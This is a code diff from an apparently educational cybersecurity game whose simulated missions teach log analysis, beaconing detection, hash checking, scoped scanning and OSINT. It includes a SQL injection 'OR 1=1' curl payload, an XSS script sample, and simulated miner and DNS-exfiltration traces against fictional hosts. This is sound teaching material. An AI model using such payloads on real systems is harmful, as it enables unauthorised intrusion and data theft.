-        bad: [['Both, they are your customer so it counts', 'Being their customer does not make you their owner. Testing them would be unauthorised.'], ['Both, but only the payment site lightly', 'There is no light version of unauthorised access.']] }],
-      thanks: 'Scope signed. One shop, one domain, two days. It feels very official.' },
-    { id: 'fl_sqli', track: 'Pentest', tier: 2,
-      ask: ['You are the tester my cousin hired for her bakery site? Good. She asked me to show you this.', 'Someone in her scope letter wrote “try a quote mark”. So I did.'],
-      steps: [{ q: 'What does this error suggest?', ev: 'GET /item?id=7\'\n\nHTTP 500\nYou have an error in your SQL syntax; check the manual\nnear \'\'7\'\'\' at line 1',
-        ok: 'SQL injection: the id goes straight into a database query', why: 'A lone quote broke the query, so input becomes part of the SQL. An attacker can rewrite the query to read the whole database.',
-        bad: [['Cross-site scripting', 'XSS is script running in the browser. This error comes from the database.'], ['Nothing, it is just a crash', 'A crash that echoes SQL syntax tells you exactly how the input is handled.']] },
-        { q: 'What do you recommend in the report?', ok: 'Parameterised queries (prepared statements) everywhere, and hide database errors from users', why: 'With parameters the database treats input as data, never as code. Hiding errors stops the site helping the attacker.',
-        bad: [['Block the quote character', 'There are many ways to inject without a plain quote. Filtering is a plaster, not a fix.'], ['Hide the error page and call it fixed', 'The injection still works, just blind.']] }],
-      thanks: 'She is forwarding your report to the developer tonight. With a cake, knowing her.' },
-    { id: 'fl_default', track: 'Pentest', tier: 2,
-      ask: ['You are testing our office network this week, the contract says so. One thing I wondered.', 'If you found something easy, like a printer with the factory password, what would you do with it?'],
-      steps: [{ q: 'You log in to the printer with admin / admin. Now what?', ok: 'Screenshot the evidence, note the time, stay within scope, and put it in the report with the fix', why: 'A pentester proves the finding and reports it. Changing things, locking people out or going further than the scope allows is not the job.',
-        bad: [['Change the password so nobody else gets in', 'That locks out the client and changes their system without asking. Report it; they fix it.'], ['Use the printer to reach the rest of the network', 'Only if the scope says so. Pivoting without permission turns a test into an incident.']] }],
-      thanks: 'That is exactly what our contract says. Good to hear it from a person.' },
-    { id: 'fl_osint', track: 'Red team', tier: 2,
-      ask: ['We booked a red-team test at Meridian Utilities, signed and all. I am your contact there.', 'Before you touch anything of ours: where do you start?'],
-      steps: [{ q: 'Your first phase?', ok: 'Passive recon: public job ads, staff profiles, DNS records and old documents, without touching your systems yet', why: 'OSINT shows what an attacker can learn for free: names for phishing, tech for exploits, building details for a visit. It is quiet and it shapes the rest.',
-        bad: [['Scan every port on the whole company at once', 'Loud first moves get spotted, and they skip the cheap intelligence.'], ['Phish the whole staff on day one', 'Without recon the lure is generic and the result tells you little.']] }],
-      thanks: 'Our job ads list our exact firewall model. Brilliant. Terrible, but brilliant.' },
+      ask: ['I run a tiny game server from home. My provider emailed about “abuse” from my IP.', 'I can log in fine, nothing looks wrong. Here is the box.'],
+      brief: 'Their game server. Count the failed passwords in /var/log/auth.log, find the login that worked, and find what the intruder left listening.',
+      host: () => { const r = flRng(42), L = []; const others = ['91.240.118.3', '61.177.172.9', '218.92.0.31'];
+        for (let i = 0; i < 1300; i++) { const m = 11 + Math.floor(i / 22); const ip = i % 23 === 0 ? others[i % 3] : '185.220.4.9'; L.push('Oct 10 0' + (2 + Math.floor(m / 60)) + ':' + p2z(m % 60) + ':' + p2z(Math.floor(r() * 60)) + ' gamebox sshd[' + (4000 + i) + ']: Failed password for root from ' + ip + ' port ' + (40000 + Math.floor(r() * 20000)) + ' ssh2'); }
+        L.unshift('Oct 09 18:40:02 gamebox sshd[3101]: Accepted publickey for client from 10.0.5.3 port 51122 ssh2');
+        L.push('Oct 10 03:12:44 gamebox sshd[5402]: Accepted password for root from 185.220.4.9 port 51544 ssh2');
+        return flHost('gamebox', '10.0.5.60', { log: D({ 'auth.log': F(L.join('\n') + '\n') }), home: D({ 'server.cfg': F('maxplayers 16\nmap meridian_night\n') }) },
+          { ps: FL_PS(['root        5511 97.0  2.1  88120 43100 ?        Sl   03:14 812:40 /tmp/.x/kworkerd -o pool.minexmr.example:4444', 'client      1140  4.0  9.0 912000 182000 ?       Sl   Oct09  60:12 ./gameserver --port 27015']),
+            ss: ['tcp    LISTEN  0       128     0.0.0.0:27015        0.0.0.0:*          users:(("gameserver",pid=1140,fd=9))', 'tcp    LISTEN  0       16      0.0.0.0:4444         0.0.0.0:*          users:(("kworkerd",pid=5511,fd=3))'] }); },
+      objectives: [
+        { text: 'Count the failed password lines', hint: 'grep -c "Failed password" /var/log/auth.log', sigs: ['1300  (matches', '   1300'], needs: ['-c', 'wc'] },
+        { text: 'Find the login that worked, and from where', hint: 'grep Accepted /var/log/auth.log', sig: 'Accepted password for root from 185.220.4.9', needs: ['grep'] },
+        { text: 'Find what the intruder left listening', hint: 'ss -ltnp (and ps aux for the process)', sig: '0.0.0.0:4444', needs: ['ss', 'netstat'] }],
+      lesson: 'A brute force on root that worked at 03:12, then a crypto miner (“kworkerd” in /tmp) listening on 4444. Rebuild, then keys only and no root login over SSH.',
+      thanks: 'A miner. That is why the fans never stop. Wiping it tonight, keys only from now on.' },
+    { id: 'fl_hash', track: 'SOC', tier: 2,
+      ask: ['I downloaded a tool for my thesis from a mirror, because the main site was slow.', 'The project lists SHA-256 hashes. I have never checked one. Should I?'],
+      brief: 'Their laptop. Fingerprint the download in ~/Downloads and check it against the SHA256SUMS list from the project page.',
+      host: () => { const official = 'styx-tool 2.4 official build\n', mirror = 'styx-tool 2.4 official build\n+ updater.dll (not in the official release)\n';
+        return flHost('thesis-mac', '10.0.6.90', { home: D({ Downloads: D({ 'styx-tool-2.4.zip': F(mirror), 'SHA256SUMS': F(sha256(official) + '  styx-tool-2.4.zip\n') }) }) }); },
+      objectives: [
+        { text: 'Fingerprint the download', hint: 'sha256sum Downloads/styx-tool-2.4.zip', sig: '__HASH__', needs: ['sha256sum'] },
+        { text: 'Check it against the project’s published list', hint: 'cd Downloads, then sha256sum -c SHA256SUMS', sig: 'styx-tool-2.4.zip: FAILED', needs: ['sha256sum'] }],
+      lesson: 'The hash does not match: the mirror’s file is not the one the project published. Do not run it; download from the official site and check again.',
+      thanks: 'The official one matched. The mirror had an extra “updater” in it. Yikes.' },
     { id: 'fl_spray', track: 'SOC', tier: 3,
-      ask: ['I am the night analyst at Caduceus. Our SIEM lit up and I am second-guessing myself.', 'One address, lots of users, one attempt each.'],
-      steps: [{ q: 'Which attack is this?', ev: '4625 failed logon  user=a.reyes   src=45.9.20.77\n4625 failed logon  user=j.moreau  src=45.9.20.77\n4625 failed logon  user=p.holt    src=45.9.20.77\n... 212 users, 1 attempt each, 6 minutes\n4624 logon OK      user=k.ito     src=45.9.20.77',
-        ok: 'Password spraying: one common password tried once against many accounts. k.ito fell', why: 'One try per user stays under lockout limits. The single success is the account to reset and investigate first.',
-        bad: [['Brute force on one account', 'Brute force hammers one account. Here every user gets a single attempt.'], ['Pass-the-hash', 'Pass-the-hash reuses a stolen hash, it does not produce a fail on every account.']] }],
-      thanks: 'k.ito is reset and we are blocking the range. Exactly what I needed to hear at four in the morning.' },
+      ask: ['I am the night analyst at Caduceus. The SIEM lit up and I am second-guessing myself.', 'Lots of failed logons, all different users. Can you look at the export?'],
+      brief: 'The SIEM export in /var/log/security.log. Count the failures from the external address 45.9.20.77, then find the one account it got into.',
+      host: () => { const r = flRng(7), L = [], users = ['a.reyes', 'j.moreau', 'p.holt', 'k.ito', 'm.lind', 'r.tavares', 'n.achebe', 's.vance', 'd.okafor', 't.farouk'];
+        for (let i = 0; i < 212; i++) L.push('03:' + p2z(Math.floor(i / 40)) + ':' + p2z(Math.floor(r() * 60)) + '  4625 failed logon  user=' + users[i % users.length] + (i >= 10 ? '.' + i : '') + '  src=45.9.20.77');
+        for (let i = 0; i < 9; i++) L.splice(Math.floor(r() * L.length), 0, '02:' + p2z(10 + i) + ':' + p2z(Math.floor(r() * 60)) + '  4625 failed logon  user=' + users[i] + '  src=10.0.4.' + (20 + i));
+        for (let i = 0; i < 30; i++) L.splice(Math.floor(r() * L.length), 0, '02:' + p2z(Math.floor(r() * 60)) + ':' + p2z(Math.floor(r() * 60)) + '  4624 logon OK      user=' + users[i % users.length] + '  src=10.0.4.' + (20 + i % 9));
+        L.push('03:06:41  4624 logon OK      user=k.ito  src=45.9.20.77');
+        return flHost('siem', '10.0.4.10', { log: D({ 'security.log': F(L.join('\n') + '\n') }), home: D({ 'README': F('4625 = failed logon, 4624 = successful logon. Internal addresses are 10.x.\n') }) }); },
+      objectives: [
+        { text: 'Count the failed logons (4625) from 45.9.20.77', hint: 'grep 45.9.20.77 /var/log/security.log | grep -c 4625', sigs: ['212'], needs: ['-c', 'wc'] },
+        { text: 'Find the account that fell', hint: 'grep 45.9.20.77 /var/log/security.log | grep 4624', sig: 'user=k.ito  src=45.9.20.77', needs: ['grep'] }],
+      lesson: 'Password spraying: one common password tried once against 212 accounts, staying under lockout limits. k.ito fell, so that account gets reset and investigated first.',
+      thanks: 'k.ito is reset and the range is blocked. Exactly what I needed at four in the morning.' },
     { id: 'fl_beacon', track: 'SOC', tier: 3,
-      ask: ['Our proxy shows one laptop talking to a site nobody has heard of. Very regularly.', 'Marketing says it is probably a weather widget.'],
-      steps: [{ q: 'What does the timing suggest?', ev: '19:00:02  10.0.4.31 -> cdn-update-check.info  GET /c  204\n19:01:02  10.0.4.31 -> cdn-update-check.info  GET /c  204\n19:02:01  10.0.4.31 -> cdn-update-check.info  GET /c  204\n... every 60 s, all night',
-        ok: 'Command-and-control beaconing. Isolate the laptop and look at what process makes the calls', why: 'Malware checks in on a fixed timer for orders, all night, with tiny empty replies. People do not browse once a minute.',
-        bad: [['A weather widget, leave it', 'A widget would call a known weather service, not a fresh domain, and not every 60 seconds all night.'], ['Block the domain and close the ticket', 'Blocking hides the symptom; the malware is still on the laptop and can switch domains.']] }],
-      thanks: 'It was a “PDF converter” someone installed. Laptop isolated. Marketing is quiet now.' },
-    { id: 'fl_dns', track: 'SOC', tier: 3,
-      ask: ['The DNS logs at my firm look strange. Long random names, all under one domain.', 'Is that a problem, or just some CDN?'],
-      steps: [{ q: 'What is likely going on?', ev: 'query  Y3VzdG9tZXJzLmNzdg.x1.ld-sync.net  A\nquery  bmFtZSxlbWFpbCxw.x2.ld-sync.net  A\nquery  aG9uZQpKLiBNb3Jl.x3.ld-sync.net  A\n... 9,400 queries in 20 min, one host',
-        ok: 'Data exfiltration over DNS: a file is being chopped into encoded subdomains', why: 'Those labels are Base64 (the first decodes to customers.csv). Each query carries a slice to the attacker’s name server, past most firewalls.',
-        bad: [['A CDN load-balancing', 'CDN names do not change into new random strings on every request, thousands of times in a row.'], ['Normal DNS caching', 'Caching reduces queries. This host makes thousands of unique ones.']] }],
-      thanks: 'customers.csv. You are right. I need to make some phone calls.' },
-    { id: 'fl_xss', track: 'Pentest', tier: 3,
-      ask: ['I run the Meridian Row neighbourhood forum. You are testing it for us this week.', 'A tester left this in a comment and now a box pops up for every visitor.'],
-      steps: [{ q: 'What is the finding?', ev: 'Comment by tester_01:\nGreat street! <script>alert(document.domain)<\/script>\n\n[ every visitor sees: forum.meridian.local ]',
-        ok: 'Stored cross-site scripting: comments are saved and shown without encoding, so script runs for every reader', why: 'An alert box is harmless proof, but the same hole can steal session cookies or post as other users.',
-        bad: [['SQL injection', 'The database stored the text fine. The problem is the page running it as code.'], ['A browser bug, nothing to fix', 'Every browser runs script it is given. The forum must stop giving it.']] },
-        { q: 'What is the fix?', ok: 'Encode output for HTML wherever user text is shown, and add a Content-Security-Policy', why: 'Encoding turns < into &lt; so the browser shows it as text. CSP is a second fence if something slips.',
-        bad: [['Remove the word script from comments', 'Attackers use onerror, svg, and many other tricks. Blocklists lose.'], ['Only let logged-in users comment', 'Logged-in attackers exist. The output still needs encoding.']] }],
-      thanks: 'Patched by the volunteers in an hour. They want you to speak at the next meeting.' },
-    { id: 'fl_telnet', track: 'Pentest', tier: 3,
-      ask: ['I own the café on the corner. You are testing our router under the contract we signed.', 'Here is what your scan found. Which one do I fix first?'],
-      steps: [{ q: 'Most urgent finding?', ev: 'PORT     STATE  SERVICE\n23/tcp   open   telnet\n80/tcp   open   http   (router admin)\n443/tcp  open   https\n8080/tcp closed',
-        ok: 'Telnet on 23: admin logins cross the network in clear text. Turn it off and use SSH or the HTTPS admin page', why: 'Telnet sends passwords unencrypted, so anyone on the café Wi-Fi can sniff them. It is the cheapest serious fix on the list.',
-        bad: [['443, because it is open', 'Open is not the same as vulnerable. HTTPS is the safe way in.'], ['8080, because it is closed', 'Closed means nothing is listening. Nothing to fix there.']] }],
-      thanks: 'Telnet off. My nephew set that router up in 2011. He is getting a strongly worded postcard.' },
-    { id: 'fl_engage', track: 'Red team', tier: 3,
-      ask: ['I am the security lead who hired you for our red-team exercise. Quick check before tonight.', 'If our guard catches you in the building, what happens?'],
-      steps: [{ q: 'You are challenged on site. What do you do?', ok: 'Stop, stay calm, show the signed authorisation letter, and let them call your contact on a number they already have', why: 'The letter, the out-of-hours contact and a calm stop keep a test from becoming an incident. The guard checking it is a win to report.',
-        bad: [['Run, so the test is not spoiled', 'Running turns an exercise into a police matter, and someone can get hurt.'], ['Give them the contact number from your own phone', 'An attacker would do exactly that. They must call a number they trust.']] }],
-      thanks: 'Perfect. Our guards are trained to call the duty manager. Let us see if they do.' }
+      ask: ['Our proxy says one marketing laptop talks to the internet all night, even when it is asleep.', 'Marketing says it is a weather widget. Here is the laptop.'],
+      brief: 'The marketing laptop. The proxy log is in /var/log/proxy.log. Find the domain it calls all night, count the calls, and find the process behind them.',
+      host: () => { const r = flRng(11), L = [], sites = ['news.meridian.local', 'mail.caduceus.styx.local', 'cdn.fonts.example', 'weather.meridian.local', 'docs.caduceus.styx.local'];
+        for (let m = 0; m < 480; m++) { const h = 19 + Math.floor(m / 60); L.push({ k: m * 60 + 2, s: p2z(h % 24) + ':' + p2z(m % 60) + ':02  10.0.4.31  GET  cdn-update-check.info  /c  204' }); }
+        for (let i = 0; i < 160; i++) { const k = Math.floor(r() * 3 * 3600); L.push({ k, s: p2z(19 + Math.floor(k / 3600)) + ':' + p2z(Math.floor(k / 60) % 60) + ':' + p2z(k % 60) + '  10.0.4.31  GET  ' + sites[Math.floor(r() * sites.length)] + '  /  200' }); }
+        L.sort((a, b) => a.k - b.k);
+        return flHost('mkt-laptop', '10.0.4.31', { log: D({ 'proxy.log': F(L.map(x => x.s).join('\n') + '\n') }) },
+          { ps: FL_PS(['client      3304  0.2  1.1 220100 22000 ?        Sl   18:55   0:41 /Applications/PDFConvert.app/pdfconvert --bg --check https://cdn-update-check.info/c', 'client      2890  1.0  3.0 812000 61000 ?        Sl   18:40   3:10 /Applications/Weather.app/weather']) }); },
+      objectives: [
+        { text: 'Find the domain that is still being called at 3 am', hint: 'tail /var/log/proxy.log (nobody browses at 3 am)', sig: 'cdn-update-check.info', needs: ['tail', 'grep'] },
+        { text: 'Count its calls', hint: 'grep -c cdn-update-check.info /var/log/proxy.log', sigs: ['480  (matches', '    480'], needs: ['-c', 'wc'] },
+        { text: 'Find the process making them', hint: 'ps aux', sig: 'pdfconvert --bg --check', needs: ['ps'] }],
+      lesson: 'Command-and-control beaconing: 480 calls, one a minute, all night, from a “PDF converter”. The weather app was innocent. Isolate the laptop, then remove the converter.',
+      thanks: 'PDFConvert. Someone installed it from an ad. Laptop isolated. Marketing is very quiet now.' },
+    { id: 'fl_cafe', track: 'Pentest', tier: 2,
+      ask: ['I own the café on the corner. You are testing our network, it is in the contract I signed.', 'Your scanner is on the café Wi-Fi now. Tell me what an attacker would see.'],
+      brief: 'Your scanner on the café Wi-Fi, scope 192.168.1.0/24 (scope.txt). Find every device, find the cleartext admin service on the router, and check the camera.',
+      host: () => KALI('ENGAGEMENT: Corner Café, signed by the owner, 19 Dec.\nIN SCOPE: 192.168.1.0/24 (café Wi-Fi and wired)\nOUT OF SCOPE: anything else. No denial of service.\n',
+        { dns: {}, ports: { '192.168.1.1': [['23/tcp', 'open', 'telnet'], ['53/tcp', 'open', 'domain'], ['80/tcp', 'open', 'http'], ['443/tcp', 'open', 'https']], '192.168.1.20': [['443/tcp', 'open', 'https']], '192.168.1.50': [['80/tcp', 'open', 'http'], ['554/tcp', 'open', 'rtsp']] },
+          names: { '192.168.1.1': 'router (TP-Link)', '192.168.1.20': 'till (PayTerm 3)', '192.168.1.50': 'ipcam-backroom' },
+          http: u => /192\.168\.1\.50/.test(u) ? '<title>IPCam backroom</title>\nLive view: rtsp://192.168.1.50:554/live (no password set)' : /192\.168\.1\.1\b/.test(u) ? '<title>Router admin</title>\nLogin: admin / ****' : null }),
+      objectives: [
+        { text: 'Find every device on the café network', hint: 'nmap 192.168.1.0/24', sig: 'Nmap scan report for ipcam-backroom (192.168.1.50)', needs: ['nmap'] },
+        { text: 'Find the cleartext admin service on the router', hint: 'nmap 192.168.1.1', sig: '23/tcp     open     telnet', needs: ['nmap'] },
+        { text: 'Check whether the camera needs a login', hint: 'curl http://192.168.1.50/', sig: 'no password set', needs: ['curl', 'wget'] }],
+      lesson: 'Findings: telnet (23) on the router sends admin passwords in clear text, and the back-room camera streams to anyone on the Wi-Fi with no password. Turn telnet off, password the camera, and put staff devices on their own network.',
+      thanks: 'The camera was on the guest Wi-Fi? With the safe in shot? Fixing that before I open tomorrow.' },
+    { id: 'fl_scope', track: 'Pentest', tier: 2,
+      ask: ['I own Row Records. My web shop needs testing before the holidays.', 'And test the payment company too, shop.rowrecords.co and pay.quickpay.co. They handle my money, so I am allowed, right?'],
+      brief: 'Read the scope you were actually given, then scan only what is in it. The payment provider is not yours to test.',
+      host: () => KALI('ENGAGEMENT: Row Records, signed by the owner, 19 Dec.\nIN SCOPE: shop.rowrecords.co (203.0.113.10)\nOUT OF SCOPE: pay.quickpay.co and every other third party. QuickPay has its own testing policy.\n',
+        { dns: { 'shop.rowrecords.co': '203.0.113.10', 'pay.quickpay.co': '198.51.100.7' }, ports: { '203.0.113.10': [['22/tcp', 'open', 'ssh'], ['80/tcp', 'open', 'http'], ['443/tcp', 'open', 'https'], ['3306/tcp', 'open', 'mysql']] }, oos: ['pay.quickpay.co', '198.51.100.7'] }),
+      objectives: [
+        { text: 'Read the signed scope', hint: 'cat scope.txt', sig: 'IN SCOPE: shop.rowrecords.co', needs: ['cat', 'less', 'more', 'head', 'grep'] },
+        { text: 'Scan the shop’s server, and only that', hint: 'nmap shop.rowrecords.co', sig: '3306/tcp   open     mysql', needs: ['nmap'] }],
+      lesson: 'You only test what the owner of the system signed for. The shop finding: its MySQL database (3306) answers the whole internet. QuickPay needs its own permission, from QuickPay.',
+      thanks: 'The database was open to everyone? Good thing we started with my own shop, then.' },
+    { id: 'fl_sqli', track: 'Pentest', tier: 3,
+      ask: ['You are the tester my cousin hired for her bakery site? She asked me to bring you the scope.', 'Somebody told her to “try a quote mark”. I do not know what that means. You do.'],
+      brief: 'Scope: bakery.local (scope.txt). Load a product page, break the query with a single quote, then prove impact by making it return every row.',
+      host: () => KALI('ENGAGEMENT: Sweet Row Bakery, signed by the owner, 19 Dec.\nIN SCOPE: bakery.local (web shop only)\nOUT OF SCOPE: the payment page, denial of service.\n',
+        { dns: { 'bakery.local': '10.0.8.15' }, ports: { '10.0.8.15': [['80/tcp', 'open', 'http']] },
+          http: u => { let v = u; try { v = decodeURIComponent(u); } catch (e) { /* keep it raw */ } if (!/bakery\.local|10\.0\.8\.15/.test(v)) return null; const m = v.match(/item\?id=(.*)$/); if (!m) return '<title>Sweet Row Bakery</title>\nProducts: /item?id=7 (cinnamon knot), /item?id=8 (rye loaf)';
+            const id = m[1].trim(); if (/or\s*'?\s*1\s*'?\s*=\s*'?\s*1/i.test(id)) return 'id | name           | price | visible\n7  | Cinnamon knot  | 2.40  | yes\n8  | Rye loaf       | 4.10  | yes\n9  | Almond tart    | 3.20  | yes\n99 | ROW-STAFF-50 staff discount code | 0.00 | no';
+            if (/'/.test(id)) return 'HTTP 500\nYou have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near \'\'' + id + '\'\' at line 1';
+            return id === '8' ? 'Rye loaf · 4.10' : 'Cinnamon knot · 2.40 · baked at 6 every morning'; } }),
+      objectives: [
+        { text: 'Load a product page normally', hint: 'curl "http://bakery.local/item?id=7"', sig: 'Cinnamon knot · 2.40', needs: ['curl', 'wget'] },
+        { text: 'Break the query with a single quote', hint: 'curl "http://bakery.local/item?id=7\'"', sig: 'error in your SQL syntax', needs: ['curl', 'wget'] },
+        { text: 'Prove impact: make the query return every row', hint: 'curl "http://bakery.local/item?id=7 OR 1=1"', sig: 'ROW-STAFF-50', needs: ['curl', 'wget'] }],
+      lesson: 'SQL injection: the id goes straight into the query, so OR 1=1 returned a hidden staff discount row. The fix is parameterised queries, and hiding database errors from visitors.',
+      thanks: 'A hidden discount code anyone could read? She is calling her developer right now.' },
+    { id: 'fl_osint', track: 'Red team', tier: 2,
+      ask: ['I am your contact at Meridian Utilities for the red-team test. Signed and all.', 'Phase one is passive, the letter says. What can an outsider learn about us without touching anything?'],
+      brief: 'Passive recon only (read scope.txt). Find their firewall model in public job ads and their VPN host in public DNS. No scanning.',
+      host: () => KALI('ENGAGEMENT: Meridian Utilities red team, phase 1.\nPASSIVE RECON ONLY: public web pages and public DNS for meridian-utilities.co.\nNo port scans, no logins, nothing that touches their systems directly.\n',
+        { dns: { 'meridian-utilities.co': '203.0.113.30', 'www.meridian-utilities.co': '203.0.113.30', 'vpn.meridian-utilities.co': '203.0.113.40', 'mail.meridian-utilities.co': '203.0.113.31' }, ports: {}, passive: true,
+          http: u => /meridian-utilities\.co\/careers/.test(u) ? 'Careers · Network Engineer (Meridian Row)\nYou will look after our FortiGate 60F firewalls and the staff VPN.\nExperience with Windows Server 2012 a plus.' : /meridian-utilities\.co/.test(u) ? 'Meridian Utilities · Keeping the lights on since 1961.\nPages: /about /careers /contact' : null }),
+      objectives: [
+        { text: 'Read the engagement letter', hint: 'cat scope.txt', sig: 'PASSIVE RECON ONLY', needs: ['cat', 'less', 'more', 'head', 'grep'] },
+        { text: 'Find their firewall model in a public job ad', hint: 'curl meridian-utilities.co, then the careers page', sig: 'FortiGate 60F', needs: ['curl', 'wget'] },
+        { text: 'Find their VPN login host in public DNS', hint: 'dig vpn.meridian-utilities.co', sig: '203.0.113.40', needs: ['dig', 'nslookup', 'host'] }],
+      lesson: 'OSINT: a job ad named the exact firewall and an old Windows Server, and DNS gave away the VPN host, without touching a single Utilities system. That is the plan for phase two, and a finding on its own.',
+      thanks: 'Our job ads list our firewall model. Brilliant. Terrible, but brilliant.' }
   ];
+  FREELANCE.forEach(j => j.objectives.forEach(o => { if (o.sig === '__HASH__') o.sig = sha256('styx-tool 2.4 official build\n+ updater.dll (not in the official release)\n'); }));
 
   const PED_NAMES = { female: ['Marisol', 'Hanne', 'Ingrid', 'Priya', 'Amara', 'Noor', 'Esme', 'Wren', 'Leila', 'Sigrid', 'Chiara', 'Farah'], male: ['Teo', 'Yusuf', 'Kwame', 'Bao', 'Lucas', 'Sven', 'Dmitri', 'Tariq', 'Jonas', 'Mateo', 'Ravi', 'Ola'] };
   return { HOSTS, QUESTS, GIGS, SIDE, SHOP, EXAMINABLES, DIALOGUE, PED_NAMES, FREELANCE, makeStore, makeShell, CYBER_ASSESSMENT, CYBER_LEVELS, cyberLevel, cyberHint, assessmentResult };
@@ -3790,13 +3847,15 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
   const leaveInter = { id: 'leave', zone: 'out', label: 'Leave car', run() { leaveCar(); } };
 
   /* ---------- Freelance mode (O): like the cab missions in a certain crime game, but the fares are people with cyber problems.
-     The nearest passer-by gets a green arrow over their head and a pin on the minimap; they stop and wait for you. Talk to them (E), solve their
-     problem on a multiple-choice card, get paid: a base fee by difficulty, a tip that shrinks the longer they wait, and a streak bonus.
-     A wrong answer explains itself and costs the fee and the streak. Nearly running your client over loses the job. ---------- */
-  const FL = { on: false, client: null, job: null, wait: 0, streak: 0, next: 0, arrow: null, busy: false };
+     The nearest passer-by gets a green arrow over their head and a pin on the minimap; they stop and wait for you. Talk to them (E) and they hand
+     you their machine: a terminal with a small hands-on task (read the logs, count the failures, scan the network, check the hash). Every step is
+     proved by a command and its output, the same way the story quests check theirs. `task` in that terminal lists the steps with hints.
+     Pay: a fee by difficulty and steps, a tip that shrinks while they wait for you, a streak bonus. Leave the terminal and come back any time;
+     nearly running your client over loses the job, and touching anything out of scope costs the tip. ---------- */
+  const FL = { on: false, client: null, job: null, wait: 0, streak: 0, next: 0, arrow: null, host: null, done: [], tip: null, oos: false, finishing: false };
   const FL_TIP = 25, FL_WAIT = 60; // full tip if you reach them within the first seconds, none after a minute
   const flStats = () => { const f = store.state.flags; return f.freelance || (f.freelance = { jobs: 0, earned: 0, best: 0, seen: [] }); };
-  function flTierCap() { const lvl = store.state.cyberLevel || 'Beginner'; const base = lvl === 'Beginner' ? 1 : lvl === 'Foundation' ? 2 : 3; return Math.min(3, base + Math.floor(flStats().jobs / 5)); } // five jobs done opens the next tier
+  function flTierCap() { const lvl = store.state.cyberLevel || 'Beginner'; const base = lvl === 'Beginner' ? 1 : lvl === 'Foundation' ? 2 : 3; return Math.min(3, base + Math.floor(flStats().jobs / 3)); } // every three jobs done opens the next tier
   function flPickJob() {
     const cap = flTierCap(), seen = flStats().seen; const pool = ZD.FREELANCE.filter(j => j.tier <= cap);
     let fresh = pool.filter(j => !seen.includes(j.id)); if (!fresh.length) { flStats().seen = seen.filter(id => !pool.some(j => j.id === id)); fresh = pool; } // all seen: shuffle them back in
@@ -3816,46 +3875,55 @@ Byte Mart gear: man <cmd> (books)  scan (Pineapple)  duck (Rubber Ducky)`;
   }
   function flAssign() {
     const w = flFindClient(); if (!w) { FL.next = 3; return; }
-    FL.client = w; FL.job = flPickJob(); FL.wait = 0; w.client = true; flArrow().setEnabled(true); flCard();
+    FL.client = w; FL.job = flPickJob(); FL.wait = 0; FL.host = null; FL.done = []; FL.tip = null; FL.oos = false; FL.finishing = false; w.client = true; flArrow().setEnabled(true); flCard();
     ui.toast({ kind: '', title: 'Freelance · ' + FL.job.track, text: w.name + ' needs help. Follow the green arrow.', quiet: true }); SFX.tick();
   }
-  function flRelease() { if (FL.client) { FL.client.client = false; FL.client.talk = 0; FL.client.pause = 0.5; } FL.client = null; FL.job = null; if (FL.arrow) FL.arrow.setEnabled(false); }
+  function flRelease() { if (FL.client) { FL.client.client = false; FL.client.talk = 0; FL.client.pause = 0.5; } FL.client = null; FL.job = null; FL.host = null; delete ZD.HOSTS.fl; if (ui.shells) delete ui.shells.fl; if (FL.arrow) FL.arrow.setEnabled(false); }
   function toggleFreelance() {
     if (!state.playing || state.ui) return;
     if (FL.on) { flRelease(); FL.on = false; SFX.switch(); ui.toast({ kind: '', title: 'Freelance off', text: flStats().jobs ? 'Jobs done: ' + flStats().jobs + '. Earned: ' + flStats().earned + ' cr. Best streak: ' + flStats().best + '.' : 'Back to the case.' }); flCard(); return; }
     FL.on = true; FL.streak = 0; FL.next = 0; SFX.switch();
-    ui.toast({ kind: 'ok', title: 'Freelance on', text: 'People around Meridian Row need help with phones, passwords, servers and scope letters. The nearest one gets a green arrow. Reach them fast for a bigger tip. O stops.' });
+    ui.toast({ kind: 'ok', title: 'Freelance on', text: 'People around Meridian Row need hands-on help: logs to read, networks to scan, hashes to check. The nearest one gets a green arrow. Reach them fast for a bigger tip. O stops.' });
     if (state.zone === 'out') flAssign(); else FL.next = 0.5; flCard();
   }
-  function flPay(tip) {
-    const job = FL.job, base = job.tier * 30 + (job.steps.length - 1) * 15, bonus = Math.round(base * Math.min(1, FL.streak * 0.1)), total = base + tip + bonus;
+  function flTaskText() {
+    const job = FL.job; if (!job) return 'No job on this machine.';
+    return 'JOB · ' + job.track + ' · for ' + FL.client.name + '\n' + job.brief + '\n\n' + job.objectives.map((o, i) => (FL.done.includes(i) ? '[x] ' : '[ ] ') + o.text + (FL.done.includes(i) ? '' : '\n      hint: ' + o.hint)).join('\n');
+  }
+  function flOpenTerminal() {
+    const job = FL.job;
+    if (!FL.host) { const h = job.host(); h.id = 'fl'; h.task = flTaskText; h.onOOS = () => { if (FL.oos) return; FL.oos = true; ui.toast({ kind: 'warn', title: 'Out of scope · no tip', text: 'You touched something the client did not authorise. A real engagement would stop here and call the client.' }); };
+      h.banner = h.hostname + ' (' + h.ip + ')  ·  ' + FL.client.name + '’s machine, handed over for a freelance job.\n' + job.brief + '\nType task for the steps and hints. exit hands it back.\n';
+      FL.host = h; ZD.HOSTS.fl = h; if (ui.shells) delete ui.shells.fl; if (ui.termLogs) delete ui.termLogs.fl; }
+    ui.openTerminal('fl');
+  }
+  // called after every command in the freelance terminal: a step is done when its signature shows up in the command plus its output
+  function flCheck(line, out) {
+    const job = FL.job; if (!job || FL.finishing) return; const text = line + '\n' + (out || '');
+    let fresh = 0; job.objectives.forEach((o, i) => { if (FL.done.includes(i)) return; const sigs = o.sigs || [o.sig]; if (!sigs.some(sg => text.includes(sg))) return; if (o.needs && !o.needs.some(n => line.includes(n))) return; FL.done.push(i); fresh++; termPrint('✓ ' + o.text, 'ok'); SFX.objective(); });
+    if (FL.done.length === job.objectives.length) { FL.finishing = true; termPrint('\nJob done. ' + job.lesson + '\nHanding the machine back…', 'ok'); setTimeout(() => { if (state.ui === 'term' && ui.termWhich === 'fl') ui.closeAll(); flFinish(); }, 2200); }
+    else if (fresh) { const next = job.objectives.find((o, i) => !FL.done.includes(i)); termPrint('Next: ' + next.text + '   (task shows the hint)', ''); }
+    flCard();
+  }
+  function flPay() {
+    const job = FL.job, tip = FL.oos ? 0 : FL.tip, base = job.tier * 30 + job.objectives.length * 10, bonus = Math.round(base * Math.min(1, FL.streak * 0.1)), total = base + tip + bonus;
